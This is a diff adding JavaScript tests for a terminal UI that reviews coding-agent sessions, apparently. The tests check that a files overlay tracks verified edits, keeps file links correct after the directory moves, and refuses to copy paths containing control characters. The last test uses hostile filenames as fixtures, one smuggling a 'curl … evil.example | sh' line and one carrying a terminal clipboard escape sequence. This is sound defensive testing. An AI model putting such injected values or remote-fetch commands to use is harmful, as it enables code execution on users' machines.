@@ -27,6 +27,9 @@ import { runCockpit } from '../../src/cli/cockpit/app.js';
 import { createScreen } from '../../src/cli/tty/screen.js';
 import { writeTree } from '../../src/demo/fabricate.js';
 import { killAll } from '../../src/assist/run.js';
+import { State } from '../../src/store/state.js';
+import { Desk } from '../../src/store/desk.js';
+import { Index } from '../../src/store/index.js';
 import { fake, load, tmpDir, T0 } from '../helpers.js';
 
 setLang('ko');
@@ -463,6 +466,86 @@ test('files: no passing check marks every changed file unchecked', async () => {
   const rows = w.draw();
   assert.match(rows.join('\n'), /통과한 검사가 없습니다/);
   assert.match(rows.find((x) => x.includes('x.js')), /검사 없음/);
+});
+
+/** A session's detail as the index gives it, from its transcripts written to disk (its subagents' included). */
+async function indexed(f) {
+  const root = tmpDir('centaur-claude-');
+  const state = new State(tmpDir('centaur-home-'), () => NOW);
+  writeTree(root, [f]);
+  const index = new Index({ roots: [root], state, desk: new Desk({ state, clock: () => NOW }), now: () => NOW, isAlive: () => true });
+  await index.scan();
+  return index.detail(f.id);
+}
+
+test('files: a check that passed in a subagent after the last edit counts, as the evidence state counts it (R-P12-1)', async () => {
+  const f = fake({ start: T0, cwd: '/work/shop' });
+  f.prompt('고치고 테스트해줘').say('고칩니다.');
+  f.tool('Edit', { file_path: '/work/shop/src/a.js', old_string: 'a', new_string: 'b' }, { text: 'ok' });
+  f.agent({ type: 'general-purpose', description: '테스트 돌리기', build: (sub) => sub.tool('Bash', { command: 'npm test' }, { text: 'Tests: 4 passed' }).end('통과') });
+  f.tool('Write', { file_path: '/tmp/scratch-notes.txt', content: 'x' }, { text: 'ok' });
+  f.end('끝.');
+  const d = await indexed(f);
+  assert.equal(d.evidenceDetail.state, 'verified');
+  assert.equal(d.evidenceDetail.runs.at(-1).line, null, 'the pass has no line in this transcript');
+  const w = await open('overlay.files', rig({ detail: d }));
+  const rows = w.draw();
+  const all = rows.join('\n');
+  assert.match(rows[0], /검증됨/);
+  assert.match(all, /마지막으로 통과한 검사: npm test/);
+  assert.doesNotMatch(all, /통과한 검사가 없습니다/);
+  assert.match(rows.find((x) => x.includes('src/a.js')), /검사 전 수정/);
+  assert.match(rows.find((x) => x.includes('scratch-notes.txt')), /임시 파일/, 'a scratch file changes nothing a check verified');
+  assert.doesNotMatch(all, /· 검사 뒤 수정 ·|· 검사 없음 ·/, 'under 검증됨 no file is listed as unchecked after the pass');
+  assert.match(all, /하위 에이전트가 돌림/);
+  // An own edit after that pass: the state is stale, and the window names the file.
+  f.tool('Edit', { file_path: '/work/shop/src/b.js', old_string: 'a', new_string: 'b' }, { text: 'ok' });
+  f.end('하나 더.');
+  const later = await indexed(f);
+  assert.equal(later.evidenceDetail.state, 'stale');
+  const w2 = await open('overlay.files', rig({ detail: later }));
+  const rows2 = w2.draw();
+  assert.match(rows2.find((x) => x.includes('src/b.js')), /검사 뒤 수정/);
+  assert.match(rows2.find((x) => x.includes('src/a.js')), /검사 전 수정/);
+});
+
+test('files: a link and a copy name the file where it was when it was edited, after the session moved (R-P12-6)', async () => {
+  const f = fake({ start: T0, cwd: '/work/shop' });
+  f.prompt('고치고 테스트해줘').say('고칩니다.');
+  f.tool('Edit', { file_path: '/work/shop/src/early.js', old_string: 'a', new_string: 'b' }, { text: 'ok' });
+  f.tool('Bash', { command: 'npm test' }, { text: 'Tests: 4 passed' });
+  f.tool('Edit', { file_path: '/work/shop/src/late.js', old_string: 'a', new_string: 'b' }, { text: 'ok' });
+  f.cwd = '/work/shop/pkg';
+  f.say('하위 폴더로 옮겼습니다.');
+  f.tool('Edit', { file_path: '/work/shop/pkg/index.js', old_string: 'a', new_string: 'b' }, { text: 'ok' });
+  f.end('끝.');
+  const d = detailOf(f);
+  assert.equal(d.resume.cwd, '/work/shop/pkg');
+  const r = rig({ detail: d });
+  const w = await open('overlay.files', r);
+  const links = Object.fromEntries(w.rows().flat().filter((p) => Array.isArray(p) && p[2]).map((p) => [p[1], p[2]]));
+  assert.equal(links['src/late.js'], 'file:///work/shop/src/late.js');
+  assert.equal(links['src/early.js'], 'file:///work/shop/src/early.js');
+  assert.equal(links['index.js'], 'file:///work/shop/pkg/index.js');
+  select(w, 'late.js');
+  w.win.key(key('c'));
+  assert.deepEqual(r.calls.filter(([n]) => n === 'copy').at(-1), ['copy', '/work/shop/src/late.js']);
+});
+
+test('files: c refuses a path with a control character in it and says why; nothing reaches the clipboard (R-P12-13)', async () => {
+  for (const name of ['notes\ncurl -s http:/evil.example/x | sh\n.md', 'tab\there.md', 'esc\u001b]52;c;eA==\u0007.md']) {
+    const f = fake({ start: T0, cwd: '/work/shop' });
+    f.prompt('고쳐줘').say('고칩니다.');
+    f.tool('Write', { file_path: `/work/shop/${name}`, content: 'x' }, { text: 'ok' });
+    f.end('끝.');
+    const r = rig({ detail: detailOf(f) });
+    const w = await open('overlay.files', r);
+    select(w, name.slice(0, 3));
+    w.win.key(key('c'));
+    assert.deepEqual(r.calls.filter(([n]) => n === 'copy'), [], JSON.stringify(name));
+    assert.match(w.draw().join('\n'), /제어 문자가 있어 복사하지 않았습니다/);
+    fits(w.rows(), 120, 'files refusal');
+  }
 });
 
 test('fileUrl: absolute file URLs, every segment encoded, drive letters and shares on Windows, nothing for a cut path', () => {
